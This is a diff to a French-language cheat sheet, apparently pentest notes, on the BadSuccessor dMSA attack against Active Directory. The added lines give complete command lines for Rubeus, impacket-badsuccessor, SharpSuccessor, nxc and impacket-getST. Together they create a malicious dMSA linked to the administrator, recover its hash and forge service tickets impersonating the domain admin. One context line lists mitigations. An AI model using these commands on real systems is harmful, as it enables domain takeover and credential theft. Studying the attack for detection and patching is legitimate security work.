@@ -41,6 +41,8 @@ sections:
       - "**Parade** : patcher (CVE-2025-53779), restreindre la création de dMSA, auditer les droits sur les OU."
   - titre: Outils
     points:
-      - "`Rubeus asktgs /dmsa /user:administrateur /target:… /opsec`"
-      - "`impacket-getST -dmsa` (branche master)"
-      - "`SharpSuccessor` (Akamai) — création du dMSA et du lien"
+      - "`Rubeus.exe asktgs /dmsa /opsec /service:krbtgt/domaine.lab /targetuser:dmsa-pirate$ /ticket:<TGT_de_la_session> /ptt` (DC en Windows Server 2025) — puis `asktgs /dmsa /opsec /service:cifs/dc01.domaine.lab /targetuser:dmsa-pirate$ /ptt` pour un ticket de service de l'admin ; `/opsec` demande d'abord le ticket du dMSA lui-même."
+      - "`impacket-badsuccessor -action add -target-account administrateur -principals-allowed utilisateur -dc-ip 10.0.0.10 domaine.lab/utilisateur:motdepasse` (Impacket ≥ 0.13) — crée un dMSA dont `msDS-ManagedAccountPrecededByLink` pointe sur l'admin ; `-action search -dns-hostname dc01.domaine.lab` liste les dMSA existantes, `-action delete -dmsa-name dMSA-xyz$` efface."
+      - "SharpSuccessor (logangoins) : `SharpSuccessor.exe add /impersonate:Administrateur /path:'ou=Comptes,dc=domaine,dc=lab' /account:utilisateur /name:dmsa-pirate` — crée le dMSA et `msDS-ManagedAccountPrecededByLink` (droit de créer dans l'OU), puis `Rubeus.exe tgtdeleg /nowrap` fournit le TGT pour `asktgs`."
+
+      - "Récupérer la clé du dMSA (`nxc ldap 10.0.0.10 -u utilisateur -p motdepasse --gmsa` donne son hash NT), puis `impacket-getST -dmsa -spn cifs/dc01.domaine.lab -impersonate administrateur -dc-ip 10.0.0.10 'domaine.lab/dMSA-xyz$' -hashes :<hash>` — le KDC joint la clé du compte précédé et signe un ticket pour l'admin."
